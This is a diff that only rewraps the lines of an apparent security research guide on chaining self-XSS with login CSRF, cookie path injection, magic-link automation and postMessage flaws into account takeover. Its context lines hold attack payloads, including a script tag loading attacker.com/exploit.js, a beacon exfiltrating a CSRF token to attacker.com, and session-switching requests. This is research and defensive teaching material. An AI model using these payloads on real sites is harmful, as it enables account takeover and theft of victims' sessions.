@@ -2,9 +2,12 @@
 
 ## Overview
 
-Self-XSS dismissed as unexploitable alone. Chained w/ login CSRF, persistent CSRF tokens, path-scoped cookie injection, magic link automation, or postMessage trust violations → full ATO.
+Self-XSS dismissed as unexploitable alone. Chained w/ login CSRF, persistent
+CSRF tokens, path-scoped cookie injection, magic link automation, or postMessage
+trust violations → full ATO.
 
-Core pattern: force victim into attacker's session → execute attacker's payload → extract/abuse victim's session.
+Core pattern: force victim into attacker's session → execute attacker's payload
+→ extract/abuse victim's session.
 
 ---
 
@@ -49,9 +52,12 @@ Login CSRF → victim enters attacker session → XSS fires → CSRF token stole
 attacker+<script src="https://attacker.com/exploit.js"></script>@xss.com
 ```
 
-XSS fires on any session loading confirmation dialog or profile rendering for this account.
+XSS fires on any session loading confirmation dialog or profile rendering for
+this account.
 
-**Multi-session note:** If email confirmation blocks payload address for login, maintain two simultaneous attacker sessions. Change on session B triggers XSS on session A (same account, different tab) → payload active before victim arrives.
+**Multi-session note:** If email confirmation blocks payload address for login,
+maintain two simultaneous attacker sessions. Change on session B triggers XSS on
+session A (same account, different tab) → payload active before victim arrives.
 
 ### Step 2 — Login CSRF Page
 
@@ -72,7 +78,8 @@ new Image().src = 'https://attacker.com/steal?t=' + csrf;
 
 ### Step 4 — Use Stolen CSRF Token After Victim Re-authenticates
 
-Token is device-bound and never rotated — remains valid after victim logs back into own account.
+Token is device-bound and never rotated — remains valid after victim logs back
+into own account.
 
 ```http
 POST /account/change-email HTTP/1.1
@@ -103,8 +110,10 @@ Self-XSS in attacker dashboard → Login CSRF → victim enters attacker session
 
 Browser/server mismatch:
 
-- **Browser:** sends cookies ordered by path specificity — `/my/` cookie before `/` cookie
-- **PHP:** `$_COOKIE` contains only **first occurrence** of duplicate cookie name
+- **Browser:** sends cookies ordered by path specificity — `/my/` cookie before
+  `/` cookie
+- **PHP:** `$_COOKIE` contains only **first occurrence** of duplicate cookie
+  name
 
 ### Phase 1 — Embed Payload in Attacker Dashboard
 
@@ -133,16 +142,19 @@ Attacker's cookie server must respond with `Access-Control-Allow-Origin: *`.
 
 ### Phase 4 — RCE via Admin Capability
 
-JS payload programmatically performs admin install flow (e.g., plugin ZIP upload/install) → webshell.
+JS payload programmatically performs admin install flow (e.g., plugin ZIP
+upload/install) → webshell.
 
 ### Alternate Trigger: Admin Impersonation Feature
 
-If login CSRF patched, path-scoped cookie attack works if admin uses "impersonate user" or "view as" to preview attacker's account.
+If login CSRF patched, path-scoped cookie attack works if admin uses
+"impersonate user" or "view as" to preview attacker's account.
 
 ### CVEs (Moodle reference)
 
 - **CVE-2018-16854**: Login CSRF — fixed by adding CSRF token to login form
-- **CVE-2019-3847**: Impersonation XSS — fixed by forcing `forceclean=true` in impersonated sessions
+- **CVE-2019-3847**: Impersonation XSS — fixed by forcing `forceclean=true` in
+  impersonated sessions
 
 ---
 
@@ -184,9 +196,12 @@ var checkClosed = setInterval(function() {
 }, 1000);
 ```
 
-**Mechanism:** If victim already signed into Google, OAuth completes automatically. XSS context polls `exploitWindow.document.cookie` to extract victim session cookie.
+**Mechanism:** If victim already signed into Google, OAuth completes
+automatically. XSS context polls `exploitWindow.document.cookie` to extract
+victim session cookie.
 
-**Requirement:** Session cookie must not have `HttpOnly`. If it does, use CSRF/GraphQL/OAuth extraction instead.
+**Requirement:** Session cookie must not have `HttpOnly`. If it does, use
+CSRF/GraphQL/OAuth extraction instead.
 
 ### Step 3 — Automated Quick Login Delivery
 
@@ -206,7 +221,8 @@ setTimeout(() => {
 }, 5000);
 ```
 
-`readEmail.php` calls Google Apps Script querying Gmail API for latest Quick Login email, returns extracted magic link.
+`readEmail.php` calls Google Apps Script querying Gmail API for latest Quick
+Login email, returns extracted magic link.
 
 ### Limitations
 
@@ -234,9 +250,13 @@ Login CSRF → victim enters attacker session → Attacker's nonce enables billi
 
 ### Technique 4a — Self-XSS via Third-Party Payment Iframe postMessage
 
-Billing endpoint embeds payment provider iframe. Parent registers `message` listener accepting provider's origin. On `learnMore` message type, injects payload directly into DOM.
+Billing endpoint embeds payment provider iframe. Parent registers `message`
+listener accepting provider's origin. On `learnMore` message type, injects
+payload directly into DOM.
 
-**Self-XSS constraint bypass:** billing endpoint requires `user_id` and `nonce` server-generated for logged-in user. Login CSRF forces victim into attacker's session → attacker's own valid nonce reused.
+**Self-XSS constraint bypass:** billing endpoint requires `user_id` and `nonce`
+server-generated for logged-in user. Login CSRF forces victim into attacker's
+session → attacker's own valid nonce reused.
 
 ### Technique 4b — GraphQL Device Account Enumeration
 
@@ -247,7 +267,8 @@ Content-Type: application/x-www-form-urlencoded
 __a=1&fb_dtsg={attacker_dtsg}&doc_id=3114557815333936&variables={}
 ```
 
-Response contains form inputs for device-based login with pre-populated values for each saved account.
+Response contains form inputs for device-based login with pre-populated values
+for each saved account.
 
 ### Technique 4c — Device-Based Login Without Password or 2FA
 
@@ -259,7 +280,8 @@ Content-Type: application/x-www-form-urlencoded
 {extracted form parameters}
 ```
 
-Switches active session to victim's account. No password, no 2FA, no user interaction.
+Switches active session to victim's account. No password, no 2FA, no user
+interaction.
 
 ### Technique 4d — Blob URL Persistence Across Session Transitions
 
@@ -307,11 +329,26 @@ fb_dtsg={victim_dtsg}&client_id=124024574287414&redirect_uri=https://staticxx.fa
 
 ## Key Takeaways
 
-1. **Self-XSS is never isolated.** Always investigate login CSRF, CSRF token rotation, path-scoped cookie behaviour, and impersonation features in parallel.
-2. **Login endpoints are under-protected.** "Logging in doesn't change state" misconception — it changes who is authenticated, enabling all downstream chains.
-3. **CSRF tokens must rotate on session changes.** Device-bound token never rotated can be pre-stolen, used after victim re-authenticates.
-4. **Browser cookie ordering is primitive.** Path-specificity ordering consistent across Chrome/Firefox. Combined with PHP `$_COOKIE` first-occurrence pattern (and equivalents), enables double-session injection without server-side bug beyond login CSRF.
-5. **"Save Login" / device session features bypass all auth factors.** Once JS executes with saved accounts, those accounts switchable without password or 2FA.
-6. **Third-party iframes inherit trust.** `postMessage` handler injecting content from trusted-origin iframe must sanitize payload.
-7. **Magic links and Quick Login are programmatic login CSRF.** Any feature sending auth link to email can be triggered server-side and automated via Gmail API.
-8. **`HttpOnly` is not complete mitigation.** If JS can make authenticated requests (CSRF, GraphQL, OAuth token extraction), session-level control achievable without `document.cookie`.
+1. **Self-XSS is never isolated.** Always investigate login CSRF, CSRF token
+   rotation, path-scoped cookie behaviour, and impersonation features in
+   parallel.
+2. **Login endpoints are under-protected.** "Logging in doesn't change state"
+   misconception — it changes who is authenticated, enabling all downstream
+   chains.
+3. **CSRF tokens must rotate on session changes.** Device-bound token never
+   rotated can be pre-stolen, used after victim re-authenticates.
+4. **Browser cookie ordering is primitive.** Path-specificity ordering
+   consistent across Chrome/Firefox. Combined with PHP `$_COOKIE`
+   first-occurrence pattern (and equivalents), enables double-session injection
+   without server-side bug beyond login CSRF.
+5. **"Save Login" / device session features bypass all auth factors.** Once JS
+   executes with saved accounts, those accounts switchable without password or
+   2FA.
+6. **Third-party iframes inherit trust.** `postMessage` handler injecting
+   content from trusted-origin iframe must sanitize payload.
+7. **Magic links and Quick Login are programmatic login CSRF.** Any feature
+   sending auth link to email can be triggered server-side and automated via
+   Gmail API.
+8. **`HttpOnly` is not complete mitigation.** If JS can make authenticated
+   requests (CSRF, GraphQL, OAuth token extraction), session-level control
+   achievable without `document.cookie`.
